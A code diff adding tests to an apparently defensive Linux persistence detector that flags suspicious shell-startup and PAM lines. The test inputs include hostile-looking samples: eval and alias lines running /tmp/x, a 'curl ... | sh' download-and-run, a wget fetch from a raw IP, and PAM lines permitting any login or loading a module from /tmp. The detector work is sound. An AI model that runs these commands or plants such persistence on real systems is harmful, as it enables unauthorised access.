@@ -321,3 +321,29 @@ def test_the_commit_reviews_bypasses_of_the_shell_and_pam_checks(tmp_path, monke
         meaning_test.search(("x " * 4000)[:linuxpersist.MAX_LINE])
         meaning_test.search(("a&" * 4000)[:linuxpersist.MAX_LINE])
     assert time.monotonic() - started < 1.0                                       # no backtracking on a long line
+
+
+def test_the_second_reviews_bypasses_of_the_shell_and_pam_checks():
+    """The commit review of 66d66969: a stock name at the start of a longer eval argument excused it; shell text
+    after an alias's closing quote was not looked at; a download with more than 400 characters before its `| sh`
+    was missed; and PAM types in capitals were not read."""
+    def said(line):
+        return [meaning for test, meaning in linuxpersist.SHELL_NOTABLE if test.search(line)]
+
+    assert said('eval "$(dircolors -b; /tmp/x)"')[0].startswith("runs text as a command")
+    assert said('eval "$(lesspipe) $(id)"')[0].startswith("runs text as a command")
+    assert said('test -r ~/.dircolors && eval "$(dircolors -b ~/.dircolors)" || eval "$(dircolors -b)"') == []
+    assert said("alias ls='ls -F'; /tmp/x")[0].startswith("replaces a common command")
+    assert said("alias ls='ls -F' && /tmp/x")[0].startswith("replaces a common command")
+    assert said("curl " + "a" * 600 + " | sh")[0].startswith("downloads something")
+    assert said("wget http://192.0.2.9/x")[0].startswith("fetches from the network")
+    assert said("alias ls='ls --color=auto'") == [] and said("echo hi") == []
+
+
+def test_pam_types_are_read_in_any_case(tmp_path, monkeypatch):
+    extra = {"/etc/pam.d/case": b"AUTH SUFFICIENT pam_permit.so\nSession required /tmp/x.so\n"}
+    monkeypatch.setattr(__import__(__name__), "CONTENTS", {**CONTENTS, **extra})
+    ix = _volume(tmp_path, monkeypatch)
+    rows, _, _ = linuxpersist.find(None, None, ix)
+    pam = {r["path"]: r["note"] for r in rows if r["kind"] == "PAM line"}
+    assert "whatever is typed" in pam["/etc/pam.d/case:1"] and "full path" in pam["/etc/pam.d/case:2"]
